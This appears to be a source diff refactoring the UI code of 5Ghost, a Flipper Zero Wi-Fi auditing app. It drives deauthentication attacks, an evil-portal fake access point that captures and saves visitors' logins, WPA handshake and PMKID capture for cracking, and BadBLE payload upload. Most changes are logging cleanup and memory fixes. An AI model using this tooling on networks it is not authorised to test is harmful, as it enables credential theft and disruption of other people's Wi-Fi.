+            app->info_skip_sync = true;
+            g5_show_ch_block(app, ch);
+            return true;
+        }
+        const int security = ap->security;
+        const int pmf = ap->pmf;
+        const int added = g5_detail_deauth_launch(app);
+        app->info_skip_sync = true;
+        scene_manager_previous_scene(app->scene_manager);
+        if(added > 0) {
+            const char* pmf_note = g5_deauth_pmf_result_text(security, pmf);
+            if(pmf_note != NULL) {
+                snprintf(popup_header, sizeof(popup_header), "PMF Required");
+                snprintf(message, sizeof(message), "%s", pmf_note);
+                app->info_skip_sync = true;
+                scene_manager_next_scene(app->scene_manager, popupScene);
+            }
+        }
+        return true;
+    }
+    return false;
+}
+
+void deauth_confirm_scene_on_exit(void* context) {
+    Ghost5App* app = context;
+    widget_reset(app->widget);
 }
 
 void config_ap_scene_on_enter(void* context);
 void portal_type_change_call_back(VariableItem* item) {
-    FURI_LOG_D(TAG, __func__);
     int index = variable_item_get_current_value_index(item);
     Ghost5App* app = variable_item_get_context(item);
     variable_item_set_current_value_text(item, captive_portals[index]);
@@ -2820,7 +3715,6 @@ void portal_type_change_call_back(VariableItem* item) {
 }
 
 void deauth_reason_change_call_back(VariableItem* item) {
-    FURI_LOG_D(TAG, __func__);
     int index = variable_item_get_current_value_index(item);
     Ghost5App* app = variable_item_get_context(item);
     variable_item_set_current_value_text(item, deauth_reasons[index]);
@@ -2836,7 +3730,6 @@ void generate_mac_address(unsigned char mac[6]) {
     mac[0] |= 0x02;
 }
 void mac_type_change_call_back(VariableItem* item) {
-    FURI_LOG_D(TAG, __func__);
     int index = variable_item_get_current_value_index(item);
     Ghost5App* app = variable_item_get_context(item);
     variable_item_set_current_value_text(item, mac_type[index]);
@@ -2874,8 +3767,6 @@ void mac_type_change_call_back(VariableItem* item) {
 }
 
 void config_attack_change_call_back(void* context, uint32_t index) {
-    FURI_LOG_D(TAG, __func__);
-    FURI_LOG_D(TAG, "%p %ld", context, index);
     Ghost5App* app = context;
     // Items: 0 Deauth Reason, 1 Portal Type, 2 Load Custom Portal, 3 Mac Type, 4 customMac (only
     // when Mac Type == "Custom"). task10 added item 2, shifting the MAC editor from 3 to 4.
@@ -2892,7 +3783,6 @@ void config_attack_change_call_back(void* context, uint32_t index) {
 }
 
 void config_attack_scene_on_enter(void* context) {
-    FURI_LOG_D(TAG, __func__);
     Ghost5App* app = context;
     VariableItem* item;
     variable_item_list_reset(app->variableList);
@@ -2936,10 +3826,8 @@ bool config_attack_scene_on_event(void* context, SceneManagerEvent event) {
     return false;
 }
 void config_attack_scene_on_exit(void* context) {
-    //Ghost5App* app = context;
-    //uart_helper_send(app->uart_helper, "STOP\n", 5);
-
-    UNUSED(context);
+    Ghost5App* app = context;
+    variable_item_list_reset(app->variableList);
 }
 
 // 5Ghost evil-portal redo (task25, problem ②): this scene used to share app->widget with four
@@ -2948,42 +3836,48 @@ void config_attack_scene_on_exit(void* context) {
 // immediate "ViewPort lockup" and nothing ever displayed. Rewritten to use a dedicated TextBox
 // view: on_enter populates it once and switches to it; arriving credentials only push new text via
 // text_box_set_text() — no widget_reset, no recursive on_enter, no redundant view switch.
-static const char* const EVIL_CREDS_PLACEHOLDER =
-    "Fake AP is up.\nWaiting for a client to open\nthe portal and sign in.\nCaptured logins show below.";
-
 void evil_creds_scene_on_enter(void* context) {
-    FURI_LOG_D(TAG, __func__);
     Ghost5App* app = context;
     text_box_reset(app->text_box);
     text_box_set_font(app->text_box, TextBoxFontText);
-    // text_box stores the pointer (no copy); both globals/literals below outlive the view.
-    text_box_set_text(app->text_box, credentials[0] ? credentials : EVIL_CREDS_PLACEHOLDER);
+    g5_format_evil_status(
+        app->evil_status, sizeof(app->evil_status), app->evil_target_ch, app->evil_actual_ch);
+    // text_box stores the pointer (no copy); app->credentials and app->evil_status outlive the view.
+    text_box_set_text(
+        app->text_box,
+        (app->credentials && app->credentials[0]) ? app->credentials : app->evil_status);
     view_dispatcher_switch_to_view(app->view_dispatcher, evilCredsView);
 }
 
 bool evil_creds_scene_on_event(void* context, SceneManagerEvent event) {
-    FURI_LOG_D(TAG, __func__);
     Ghost5App* app = context;
     // Credential arrived on the UART worker thread (GHOST_EVT_EV_CRED). The worker only buffered
-    // it into the `credentials`/`ev_last` globals; the SD write + GUI update must run here on the
+    // it into app->credentials/ev_last; the SD write + GUI update must run here on the
     // main thread. Just refresh the TextBox text — no view switch, no scene re-enter.
     if(event.type == SceneManagerEventTypeCustom && event.event == GHOST_EVT_EV_CRED) {
         ghost_save_cred(app, ev_last); // 5Ghost task9: persist capture to SD
-        text_box_set_text(app->text_box, credentials[0] ? credentials : EVIL_CREDS_PLACEHOLDER);
+        if(app->evil_status[0] == '\0') {
+            g5_format_evil_status(
+                app->evil_status,
+                sizeof(app->evil_status),
+                app->evil_target_ch,
+                app->evil_actual_ch);
+        }
+        text_box_set_text(
+            app->text_box,
+            (app->credentials && app->credentials[0]) ? app->credentials : app->evil_status);
         return true;
     }
     return false;
 }
 
 void evil_creds_scene_on_exit(void* context) {
-    FURI_LOG_D(TAG, __func__);
     Ghost5App* app = context;
     uart_helper_send(app->uart_helper, "STOP\n", 5); // tear down the fake AP on the firmware
     text_box_reset(app->text_box);
 }
 
 void mac_key_input_byte_input_callback(void* context) {
-    FURI_LOG_D(TAG, __func__);
     Ghost5App* app = context;
     snprintf(
         app->customMac,
@@ -2995,13 +3889,11 @@ void mac_key_input_byte_input_callback(void* context) {
         app->byte_input_store[3],
         app->byte_input_store[4],
         app->byte_input_store[5]);
-    FURI_LOG_D(TAG, app->customMac);
 
     scene_manager_previous_scene(app->scene_manager);
     UNUSED(context);
 }
 void custom_ap_mac_scene_on_enter(void* context) {
-    FURI_LOG_D(TAG, __func__);
     Ghost5App* app = context;
     ByteInput* byte_input = app->byteInput;
 
@@ -3015,15 +3907,12 @@ void custom_ap_mac_scene_on_enter(void* context) {
 }
 
 bool custom_ap_mac_scene_on_event(void* context, SceneManagerEvent event) {
-    FURI_LOG_D(TAG, __func__);
-
     UNUSED(context);
     UNUSED(event);
     return false;
 }
 
 void custom_ap_mac_scene_on_exit(void* context) {
-    FURI_LOG_D(TAG, __func__);
     UNUSED(context);
 }
 
@@ -3045,7 +3934,6 @@ void custom_beacon_scene_on_enter(void* context) {
 }
 
 bool custom_beacon_scene_on_event(void* context, SceneManagerEvent event) {
-    FURI_LOG_D(TAG, __func__);
     Ghost5App* app = context;
 
     FURI_LOG_I("5Ghost", "%s event.type: %d", __func__, event.type);
@@ -3055,14 +3943,12 @@ bool custom_beacon_scene_on_event(void* context, SceneManagerEvent event) {
     case SceneManagerEventTypeCustom:
         switch(event.event) {
         case SsidAPInputSceneSaveEvent:
-            FURI_LOG_D(TAG, "ssidAPLenght %d", strlen(app->ssidAP));
 
             // P4 BP-3: custom beacon uses the unified BEACON verb (continuous, single SSID).
             // Send strlen(cmd), not sizeof(cmd) — the old code shipped the whole 40-byte
             // stack buffer including uninitialised tail bytes after the '\n'.
             snprintf(cmd, sizeof(cmd), "BEACON %s\n", app->ssidAP);
             uart_helper_send(app->uart_helper, cmd, strlen(cmd));
-            FURI_LOG_D(TAG, cmd);
             scene_manager_next_scene(app->scene_manager, beaconInfoScene);
             break;
         }
@@ -3074,7 +3960,8 @@ bool custom_beacon_scene_on_event(void* context, SceneManagerEvent event) {
 }
 
 void custom_beacon_scene_on_exit(void* context) {
-    UNUSED(context);
+    Ghost5App* app = context;
+    text_input_reset(app->text_input);
 }
 
 void beacon_info_scene_on_enter(void* context) {
@@ -3113,16 +4000,43 @@ void beacon_info_scene_on_enter(void* context) {
     view_dispatcher_switch_to_view(app->view_dispatcher, beaconInfoView);
 }
 
+static void beacon_info_anim_step(Ghost5App* app) {
+    if(app->rickIndex % 4 == 0) {
+        widget_reset(app->widget);
+        widget_add_string_element(
+            app->widget, 90, 10, AlignCenter, AlignTop, FontPrimary, "Ghost");
+        if(app->rickIndex >= 4) {
+            widget_add_string_multiline_element(
+                app->widget,
+                128,
+                30,
+                AlignRight,
+                AlignCenter,
+                FontSecondary,
+                "Haunting the\nairwaves");
+        }
+        if(app->rickIndex >= 8) {
+            widget_add_string_multiline_element(
+                app->widget, 64, 53, AlignLeft, AlignCenter, FontSecondary, "5Ghost\nBeacon");
+        }
+    }
+    app->rickIndex = (app->rickIndex + 1) % GHOST_ANIM_FRAMES;
+    widget_add_icon_element(app->widget, 0, 0, ghost_anim[app->rickIndex]);
+}
+
 bool beacon_info_scene_on_event(void* context, SceneManagerEvent event) {
-    UNUSED(context);
-    UNUSED(event);
+    Ghost5App* app = context;
+    if(event.type == SceneManagerEventTypeCustom && event.event == GHOST_EVT_ANIM_TICK) {
+        beacon_info_anim_step(app);
+        return true;
+    }
     return false;
 }
 
 void beacon_info_scene_on_exit(void* context) {
-    UNUSED(context);
     Ghost5App* app = context;
     furi_timer_stop(app->timer);
+    widget_reset(app->widget);
     uart_helper_send(app->uart_helper, "STOP\n", 5);
 }
 
@@ -3303,7 +4217,7 @@ static bool
         app->badble_load_failed = true;
         app->badble_name[0] = '\0';
     }
-    ghost_notify_saved(ok);
+    ghost_notify_saved(app, ok);
     return ok;
 }
 
@@ -3336,11 +4250,12 @@ static void ghost_load_custom_payload(Ghost5App* app) {
     }
     char basename[CUSTOM_PORTAL_BASENAME_MAX];
     ghost_portal_copy_basename(basename, sizeof(basename), furi_string_get_cstr(path));
-    static uint8_t buf[BADBLE_MAX]; // 512 — fits the fw cap; static (the FAP stack is only 2KB)
+    uint8_t* buf = malloc(BADBLE_MAX); // 512 — fits the fw cap; temp heap (off stack & .bss)
     size_t buflen = 0;
-    File* file = storage_file_alloc(storage);
+    File* file = buf ? storage_file_alloc(storage) : NULL;
     bool read_ok = false;
-    if(storage_file_open(file, furi_string_get_cstr(path), FSAM_READ, FSOM_OPEN_EXISTING)) {
+    if(file &&
+       storage_file_open(file, furi_string_get_cstr(path), FSAM_READ, FSOM_OPEN_EXISTING)) {
         uint64_t fsz = storage_file_size(file);
         size_t toread = (fsz > BADBLE_MAX) ? BADBLE_MAX :
                                              (size_t)fsz; // longer files truncate to cap
@@ -3350,18 +4265,20 @@ static void ghost_load_custom_payload(Ghost5App* app) {
         }
         storage_file_close(file);
     }
-    storage_file_free(file);
+    if(file) storage_file_free(file);
     furi_string_free(path);
     furi_record_close(RECORD_STORAGE);
     if(!read_ok) {
+        free(buf);
         app->badble_ready = false;
         app->badble_load_failed = true;
         app->badble_name[0] = '\0';
-        ghost_notify_saved(false);
+        ghost_notify_saved(app, false);
         return;
     }
     view_dispatcher_switch_to_view(app->view_dispatcher, loadingView);
     ghost_badble_upload(app, buf, buflen, basename);
+    free(buf);
 }
 
 // ── config scene (VariableItemList: Payload / Duration / Start) ──
@@ -3447,7 +4364,8 @@ bool badble_config_scene_on_event(void* context, SceneManagerEvent event) {
     return false;
 }
 void badble_config_scene_on_exit(void* context) {
-    UNUSED(context);
+    Ghost5App* app = context;
+    variable_item_list_reset(app->variableList);
 }
 
 // ── file scene (blocking SD .txt picker + upload, then back to config) ──
@@ -3629,14 +4547,14 @@ static void ghost_about_draw_callback(Canvas* canvas, void* model) {
         canvas_draw_str(canvas, tx, 46, "Test what");
         canvas_draw_str(canvas, tx, 58, "you own.");
     } else {
-        // ── page 4: firmware / version — hero fw version + status badge + caps blocks ──
+        // ── page 4: firmware / version — hero fw version + status badge + caps blocks + UID ──
         Ghost5App* app = m->app;
+        G5IdentInfo ident;
+        fw_ident_snapshot(app, &ident);
         canvas_set_font(canvas, FontSecondary);
         canvas_draw_str(canvas, 3, 9, "5Ghost FW");
         // status badge (inverted), right-aligned but clear of the page-dot column
-        const char* badge = (app->fw_status == FwOfficial)   ? "OFFICIAL" :
-                            (app->fw_status == FwUnofficial) ? "UNOFFIC." :
-                                                               "NO MODULE";
+        const char* badge = g5_ident_about_badge(ident.status, ident.auth);
         int bw = canvas_string_width(canvas, badge) + 6;
         canvas_draw_box(canvas, 118 - bw, 1, bw, 10);
         canvas_set_color(canvas, ColorWhite);
@@ -3644,17 +4562,20 @@ static void ghost_about_draw_callback(Canvas* canvas, void* model) {
         canvas_set_color(canvas, ColorBlack);
         // hero version box — frame spans pixel rows 14..31, vertical centre = row 22
         canvas_draw_frame(canvas, 3, 14, 116, 18);
-        if(app->fw_status == FwNoModule) {
+        if(ident.status == G5_FW_NO_MODULE) {
             canvas_set_font(canvas, FontPrimary);
             canvas_draw_str_aligned(canvas, 10, 22, AlignLeft, AlignCenter, "No module");
         } else {
             // FontPrimary (not FontBigNumbers) — on-device feedback: BigNumbers version was oversized.
             // AlignCenter (vertical) anchors the glyph centre to the box centre — no manual baseline math.
+            const char* ver_str = ident.fw_version[0] ? ident.fw_version : "?";
             canvas_set_font(canvas, FontPrimary);
             canvas_draw_str_aligned(
-                canvas, 8, 22, AlignLeft, AlignCenter, app->fw_version); // e.g. "2.3.0"
+                canvas, 8, 22, AlignLeft, AlignCenter, ver_str); // e.g. "2.8.0"
             canvas_set_font(canvas, FontSecondary);
-            if(fw_update_available(app)) {
+            if(ident.status == G5_FW_UNOFFICIAL) {
+                canvas_draw_str_aligned(canvas, 52, 22, AlignLeft, AlignCenter, "Unofficial");
+            } else if(fw_update_available_ver(ident.status, ident.fw_version)) {
                 char up[22];
                 snprintf(up, sizeof(up), ">%s upd", GHOST_LATEST_FW);
                 canvas_draw_str_aligned(canvas, 52, 22, AlignLeft, AlignCenter, up);
@@ -3673,7 +4594,7 @@ static void ghost_about_draw_callback(Canvas* canvas, void* model) {
             int bx =
                 30 + i * 10; // 9 blocks, pitch 10 / width 9: 30+8*10=110, +9=119 < 122 page-dots
             char c[2] = {CAPS[i], '\0'};
-            bool has = (app->fw_caps[0] != '\0') && (strchr(app->fw_caps, CAPS[i]) != NULL);
+            bool has = (ident.fw_caps[0] != '\0') && (strchr(ident.fw_caps, CAPS[i]) != NULL);
             // block = cols bx..bx+9, rows 36..44. Manual centring (NOT AlignCenter — its vertical anchor
             // uses the full font box incl. descender space, which pushes descender-less caps too high):
             //  · horizontal: (9 - glyph width)/2 so every letter's L/R margins are equal
@@ -3693,6 +4614,12 @@ static void ghost_about_draw_callback(Canvas* canvas, void* model) {
         // footer — line at 49 leaves 4px blank below the CAPS row (rows 45..48), symmetric with the 4px above (rows 32..35)
         canvas_draw_line(canvas, 3, 49, 124, 49);
         canvas_draw_str(canvas, 3, 59, "App v" GHOST_APP_VERSION);
+        char uid_lbl[G5_IDENT_UID_LBL_MAX];
+        if(g5_ident_format_uid_label(
+               ident.status, ident.auth, ident.uid, ident.uid_seen, uid_lbl, sizeof(uid_lbl))) {
+            int uw = canvas_string_width(canvas, uid_lbl);
+            canvas_draw_str(canvas, 124 - uw, 59, uid_lbl);
+        }
     }
 }
 
@@ -3745,7 +4672,7 @@ void popup_scene_on_enter(void* context) {
     popup_reset(app->popup);
     // Use the full screen for the error copy. The former x=0/AlignCenter coordinates placed half
     // the text off-screen, so the ready gate showed only the dolphin icon with no explanation.
-    popup_set_header(app->popup, "ERROR", 64, 7, AlignCenter, AlignTop);
+    popup_set_header(app->popup, popup_header, 64, 7, AlignCenter, AlignTop);
     popup_set_text(app->popup, message, 64, 25, AlignCenter, AlignTop);
     view_dispatcher_switch_to_view(app->view_dispatcher, popupView);
     UNUSED(context);
@@ -3758,14 +4685,13 @@ bool popup_scene_on_event(void* context, SceneManagerEvent event) {
 }
 
 void popup_scene_on_exit(void* context) {
-    // Clear the shared error buffer so the next error starts fresh (symmetric with
-    // credentials[0]='\0'; the ERR: handler also overwrites from offset 0).
+    Ghost5App* app = context;
+    popup_reset(app->popup);
     message[0] = '\0';
-    UNUSED(context);
+    snprintf(popup_header, sizeof(popup_header), "ERROR");
 }
 
 void security_change_callback(VariableItem* item) {
-    FURI_LOG_D(TAG, __func__);
     int index = variable_item_get_current_value_index(item);
     Ghost5App* app = variable_item_get_context(item);
     variable_item_set_current_value_text(item, securityType[index]);
@@ -3774,15 +4700,24 @@ void security_change_callback(VariableItem* item) {
 }
 
 void channel_change_callback(VariableItem* item) {
-    FURI_LOG_D(TAG, __func__);
     int index = variable_item_get_current_value_index(item);
     Ghost5App* app = variable_item_get_context(item);
-    variable_item_set_current_value_text(item, channelList[index]);
+    char ch_buf[8];
+    ghost_format_channel(ch_buf, sizeof(ch_buf), (uint8_t)index);
+    variable_item_set_current_value_text(item, ch_buf);
     app->channelAP = index;
+}
+
+static void config_ap_text_input_done(void* context) {
+    Ghost5App* app = context;
+    view_dispatcher_send_custom_event(app->view_dispatcher, GHOST_EVT_CONFIG_AP_REBUILD);
 }
 
 static void config_ap_start(Ghost5App* app) {
     char cmd[100] = "";
+    int actual_ch = (app->channelAP < GHOST_CHANNEL_COUNT) ? (int)kChannelNums[app->channelAP] : 0;
+    app->evil_target_ch = 0;
+    app->evil_actual_ch = actual_ch;
     if(app->securityAP == 1) {
         snprintf(cmd, 74, "PASSWORD %s\n", app->passwordAP);
         uart_helper_send(app->uart_helper, cmd, strlen(cmd));
@@ -3791,34 +4726,31 @@ static void config_ap_start(Ghost5App* app) {
     snprintf(cmd, 25, "APMAC %s\n", app->customMac);
     uart_helper_send(app->uart_helper, cmd, strlen(cmd));
     furi_delay_ms(200);
-    snprintf(cmd, 25, "CHANNEL %s\n", channelList[app->channelAP]);
+    snprintf(cmd, 25, "CHANNEL %d\n", actual_ch);
     uart_helper_send(app->uart_helper, cmd, strlen(cmd));
     furi_delay_ms(200);
     snprintf(cmd, 13, "PORTAL %d\n", app->captivePortal);
     uart_helper_send(app->uart_helper, cmd, strlen(cmd));
     furi_delay_ms(200);
     snprintf(cmd, 48, "APSTART %s\n", app->ssidAP);
-    FURI_LOG_D(TAG, "%s", app->ssidAP);
     uart_helper_send(app->uart_helper, cmd, strlen(cmd));
     scene_manager_next_scene(app->scene_manager, evilCredsScene);
 }
 
 void config_ap_change_call_back(void* context, uint32_t index) {
-    FURI_LOG_D(TAG, __func__);
-    FURI_LOG_D(TAG, "%p %ld", context, index);
     Ghost5App* app = context;
     if(index == app->config_ap_layout.ap_name) {
         text_input_reset(app->text_input);
         text_input_set_header_text(app->text_input, "Acces Point Name");
         text_input_set_result_callback(
-            app->text_input, config_ap_scene_on_enter, app, app->ssidAP, app->ssidAPLength, true);
+            app->text_input, config_ap_text_input_done, app, app->ssidAP, app->ssidAPLength, true);
         view_dispatcher_switch_to_view(app->view_dispatcher, apNameTextInputView);
     } else if(index == app->config_ap_layout.password) {
         text_input_reset(app->text_input);
         text_input_set_header_text(app->text_input, "Acces Point Password");
         text_input_set_result_callback(
             app->text_input,
-            config_ap_scene_on_enter,
+            config_ap_text_input_done,
             app,
             app->passwordAP,
             app->passwordAPLength,
@@ -3849,11 +4781,10 @@ void config_ap_change_call_back(void* context, uint32_t index) {
 }
 
 void config_ap_scene_on_enter(void* context) {
-    FURI_LOG_D(TAG, __func__);
     Ghost5App* app = context;
     VariableItem* item;
     app->menuIndex = CreateAP;
-    credentials[0] = '\0';
+    ghost_creds_clear(app);
     app->creds_path[0] = '\0'; // start a new creds file for this AP session
     variable_item_list_reset(app->variableList);
     app->config_ap_layout = ghost_config_ap_layout(
@@ -3878,8 +4809,11 @@ void config_ap_scene_on_enter(void* context) {
     }
 
     furi_check(row++ == app->config_ap_layout.channel);
-    item = variable_item_list_add(app->variableList, "Channel", 59, channel_change_callback, app);
-    variable_item_set_current_value_text(item, channelList[app->channelAP]);
+    item = variable_item_list_add(
+        app->variableList, "Channel", GHOST_CHANNEL_COUNT, channel_change_callback, app);
+    char ch_buf[8];
+    ghost_format_channel(ch_buf, sizeof(ch_buf), app->channelAP);
+    variable_item_set_current_value_text(item, ch_buf);
     variable_item_set_current_value_index(item, app->channelAP);
 
     furi_check(row++ == app->config_ap_layout.portal_type);
@@ -3919,12 +4853,7 @@ void config_ap_scene_on_enter(void* context) {
 }
 
 bool config_ap_scene_on_event(void* context, SceneManagerEvent event) {
-    FURI_LOG_D(TAG, __func__);
     Ghost5App* app = context;
-
-    FURI_LOG_I("5Ghost", "%s event.type: %d", __func__, event.type);
-    FURI_LOG_I("5Ghost", "%s event.event: %ldd", __func__, event.event);
-    char cmd[40];
     switch(event.type) {
     case SceneManagerEventTypeCustom:
         if(event.event == GHOST_EVT_LOAD_PORTAL) {
@@ -3939,14 +4868,6 @@ bool config_ap_scene_on_event(void* context, SceneManagerEvent event) {
             config_ap_start(app);
             return true;
         }
-        switch(event.event) {
-        case SsidAPInputSceneSaveEvent:
-            FURI_LOG_D(TAG, "ssidAPLenght %d", strlen(app->ssidAP));
-
-            snprintf(cmd, 6 + strlen(app->ssidAP) + 2, "BSSID %s\n", app->ssidAP);
-            FURI_LOG_D(TAG, cmd);
-            break;
-        }
         return true;
     default:
         break;
@@ -3955,7 +4876,9 @@ bool config_ap_scene_on_event(void* context, SceneManagerEvent event) {
 }
 
 void config_ap_scene_on_exit(void* context) {
-    UNUSED(context);
+    Ghost5App* app = context;
+    variable_item_list_reset(app->variableList);
+    text_input_reset(app->text_input);
 }
 
 // ---- 5Ghost P2: handshake capture scenes ------------------------------------
@@ -3992,17 +4915,18 @@ static void handshake_scan_aps(Ghost5App* app) {
     app->wifiList = NULL;
     app->wifiCount = 0;
 
-    uart_helper_send(app->uart_helper, "LISTAP\n", 7);
     scanFinish = false;
+    ghost_listap_begin(app);
     int times = 0;
     // LISTAP sweeps 38 channels at 280ms each (~10.6s) before emitting AP:/SCAN:OK.
-    while(scanFinish == false && times < 50) {
-        notification_message(app->notif, &seq_scan_pulse); // 5Ghost task8: dim-blue scanning pulse
+    const int wait_ticks = ghost_listap_wait_ticks(app);
+    while(scanFinish == false && times < wait_ticks) {
+        ghost_flipper_led_scan_pulse(app); // 5Ghost task8 / RGB-06: gated dim-blue scanning pulse
         furi_delay_ms(500);
         times++;
     }
-    notification_message(
-        app->notif, &sequence_reset_blue); // 5Ghost task8: LED off when sweep ends
+    ghost_flipper_led_reset(app); // 5Ghost task8 / RGB-06: LED off when sweep ends
+    ghost_listap_finish_rows(app);
     ghost_wifi_sweep_finish(app);
 }
 
@@ -4049,6 +4973,7 @@ static void handshake_build_menu(Ghost5App* app) {
         }
         // item id = real wifiList index (capture scene indexes wifiList by selectedWifi); passing i
         // instead of a running counter keeps the mapping correct after filtering out the 2.4G rows.
+        g5_note_dfs_row(temp, sizeof(temp), app->wifiList[i].channel);
         submenu_add_item(app->submenu, temp, i, handshake_ap_item_callback, app);
         if(first_ap_id < 0) first_ap_id = i;
     }
@@ -4059,7 +4984,6 @@ static void handshake_build_menu(Ghost5App* app) {
 
 // Submenu callback: the Rescan row re-sweeps in place; any other row = a picked target AP.
 static void handshake_ap_item_callback(void* context, uint32_t index) {
-    FURI_LOG_D(TAG, __func__);
     Ghost5App* app = context;
     if(index == GHOST_AP_RESCAN_ID) {
         // Re-sweep off the submenu callback: the scene's on_event does the heavy scan/rebuild.
@@ -4068,7 +4992,7 @@ static void handshake_ap_item_callback(void* context, uint32_t index) {
     }
     app->selectedWifi = index;
     if(index < (uint32_t)app->wifiCount && !g5_tx_ch(app->wifiList[index].channel)) {
-        g5_show_rx_only(app);
+        g5_show_ch_block(app, app->wifiList[index].channel);
         return;
     }
     scene_manager_next_scene(app->scene_manager, handshakeCaptureScene);
@@ -4077,7 +5001,6 @@ static void handshake_ap_item_callback(void* context, uint32_t index) {
 // Capture Back sets ap_reuse and reopens this picker. A finished SCAN:OK opens the same
 // cache after one STOP. Otherwise this scene runs its own LISTAP.
 void handshake_select_scene_on_enter(void* context) {
-    FURI_LOG_D(TAG, __func__);
     Ghost5App* app = context;
     app->menuIndex = 0;
     if(app->ap_reuse && app->wifiCount > 0) {
@@ -4219,7 +5142,6 @@ static void handshake_draw(Ghost5App* app) {
 
 // Capture scene: deauth-trigger + capture the 4-way handshake into a PCAP on SD.
 void handshake_capture_scene_on_enter(void* context) {
-    FURI_LOG_D(TAG, __func__);
     Ghost5App* app = context;
 
     if(app->selectedWifi >= 0 && app->selectedWifi < app->wifiCount) {
@@ -4242,7 +5164,11 @@ void handshake_capture_scene_on_enter(void* context) {
     if(!g5_tx_ch(app->hs_channel)) {
         app->ap_reuse = true;
         app->hs_done = true;
-        snprintf(app->hs_error, sizeof(app->hs_error), "DFS ch — RX only");
+        snprintf(
+            app->hs_error,
+            sizeof(app->hs_error),
+            "%s",
+            g5_ch_block_short(g5_ch_cap(app->hs_channel)));
         handshake_draw(app);
         return;
     }
@@ -4333,15 +5259,17 @@ static void pmkid_scan_aps(Ghost5App* app) {
     app->wifiList = NULL;
     app->wifiCount = 0;
 
-    uart_helper_send(app->uart_helper, "LISTAP\n", 7);
     scanFinish = false;
+    ghost_listap_begin(app);
     int times = 0;
-    while(scanFinish == false && times < 50) {
-        notification_message(app->notif, &seq_scan_pulse);
+    const int wait_ticks = ghost_listap_wait_ticks(app);
+    while(scanFinish == false && times < wait_ticks) {
+        ghost_flipper_led_scan_pulse(app);
         furi_delay_ms(500);
         times++;
     }
-    notification_message(app->notif, &sequence_reset_blue);
+    ghost_flipper_led_reset(app);
+    ghost_listap_finish_rows(app);
     ghost_wifi_sweep_finish(app);
     // Same order as the scan list: strongest RSSI first. idAP travels with the row.
     // Do not sort on ap_reuse — selectedWifi is an index into the list the user left.
@@ -4379,6 +5307,7 @@ static void pmkid_build_menu(Ghost5App* app) {
         } else {
             snprintf(temp, sizeof(temp), "%s", ssid);
         }
+        g5_note_dfs_row(temp, sizeof(temp), app->wifiList[i].channel);
         submenu_add_item(app->submenu, temp, i, pmkid_ap_item_callback, app);
         if(first_ap_id < 0) first_ap_id = i;
     }
@@ -4389,7 +5318,6 @@ static void pmkid_build_menu(Ghost5App* app) {
 
 // Submenu callback: the Rescan row re-sweeps in place; any other row = a picked target AP.
 static void pmkid_ap_item_callback(void* context, uint32_t index) {
-    FURI_LOG_D(TAG, __func__);
     Ghost5App* app = context;
     if(index == GHOST_AP_RESCAN_ID) {
         // Re-sweep off the submenu callback: the scene's on_event does the heavy scan/rebuild.
@@ -4398,7 +5326,7 @@ static void pmkid_ap_item_callback(void* context, uint32_t index) {
     }
     app->selectedWifi = index;
     if(index < (uint32_t)app->wifiCount && !g5_tx_ch(app->wifiList[index].channel)) {
-        g5_show_rx_only(app);
+        g5_show_ch_block(app, app->wifiList[index].channel);
         return;
     }
     scene_manager_next_scene(app->scene_manager, pmkidCaptureScene);
@@ -4407,7 +5335,6 @@ static void pmkid_ap_item_callback(void* context, uint32_t index) {
 // Capture Back sets ap_reuse and reopens this picker. A finished SCAN:OK opens the same
 // cache after one STOP. Otherwise this scene runs its own LISTAP.
 void pmkid_select_scene_on_enter(void* context) {
-    FURI_LOG_D(TAG, __func__);
     Ghost5App* app = context;
     app->menuIndex = 0;
     if(app->ap_reuse && app->wifiCount > 0) {
@@ -4537,21 +5464,15 @@ static void pmkid_flush(Ghost5App* app) {
     Storage* storage = furi_record_open(RECORD_STORAGE);
     ghost_ensure_data_dir(storage);
     char session_id[G5_SESSION_ID_MAX];
-    char hc_path[112];
-    char json_path[112];
+    char hc_path[160];
+    char json_path[160];
     if(!ghost_resolve_session_id(app, session_id, sizeof(session_id)) ||
-       !ghost_capture_dest(
-           storage, hc_path, sizeof(hc_path), G5AuditFilePmkid22000, session_id, app->pmkid_ssid) ||
-       !ghost_capture_dest(
-           storage,
-           json_path,
-           sizeof(json_path),
-           G5AuditFilePmkidJson,
-           session_id,
-           app->pmkid_ssid)) {
+       !ghost_session_path(app, hc_path, sizeof(hc_path), G5AuditFilePmkid22000, session_id) ||
+       !ghost_session_path(app, json_path, sizeof(json_path), G5AuditFilePmkidJson, session_id)) {
         furi_record_close(RECORD_STORAGE);
         return;
     }
+    ghost_mkdir_scan_session(app, storage);
 
     if(app->pmkid_state == G5PmkidValid) {
         // .22000 record on the HEAP too — same 2KB-stack discipline as the json below and as
@@ -4574,19 +5495,20 @@ static void pmkid_flush(Ghost5App* app) {
     // A stack json[512] plus the atomic write's rename overflowed on real hardware.
     char* json = malloc(1024);
     if(json) {
+        G5IdentInfo ident;
+        fw_ident_snapshot(app, &ident);
         G5PmkidJsonIn in = {
             .session_id = session_id,
             .ssid = app->pmkid_ssid,
             .bssid = app->pmkid_bssid,
             .channel = app->pmkid_channel,
-            .fw_version = app->fw_version,
-            .fw_caps = app->fw_caps,
+            .fw_version = ident.fw_version,
+            .fw_caps = ident.fw_caps,
             .result = pmkid_state_token(app->pmkid_state),
             .essid_hex = app->pmkid_report.essid_hex,
             .pmkid_hex = app->pmkid_report.pmkid_hex,
             .reason = app->pmkid_report.reason,
             .have_22000 = app->pmkid_path[0] != '\0',
-            .artifact_hc22000 = app->pmkid_path[0] ? ghost_path_basename(app->pmkid_path) : NULL,
         };
         const size_t jn = g5_audit_build_pmkid_json(&in, json, 1024);
         if(jn > 0) ghost_evidence_atomic_write(storage, json_path, (const uint8_t*)json, jn);
@@ -4597,7 +5519,6 @@ static void pmkid_flush(Ghost5App* app) {
 
 // Capture scene: send PMKID <bssid> <ch>, then let the UART worker drive the result.
 void pmkid_capture_scene_on_enter(void* context) {
-    FURI_LOG_D(TAG, __func__);
     Ghost5App* app = context;
 
     if(app->selectedWifi >= 0 && app->selectedWifi < app->wifiCount) {
@@ -4624,7 +5545,11 @@ void pmkid_capture_scene_on_enter(void* context) {
         app->ap_reuse = true;
         app->pmkid_done = true;
         app->pmkid_state = G5PmkidError;
-        snprintf(app->pmkid_report.reason, sizeof(app->pmkid_report.reason), "DFS ch — RX only");
+        snprintf(
+            app->pmkid_report.reason,
+            sizeof(app->pmkid_report.reason),
+            "%s",
+            g5_ch_block_short(g5_ch_cap(app->pmkid_channel)));
         pmkid_draw(app);
         return;
     }
@@ -4694,22 +5619,23 @@ void pmkid_capture_scene_on_exit(void* context) {
 
 // ============================================================================
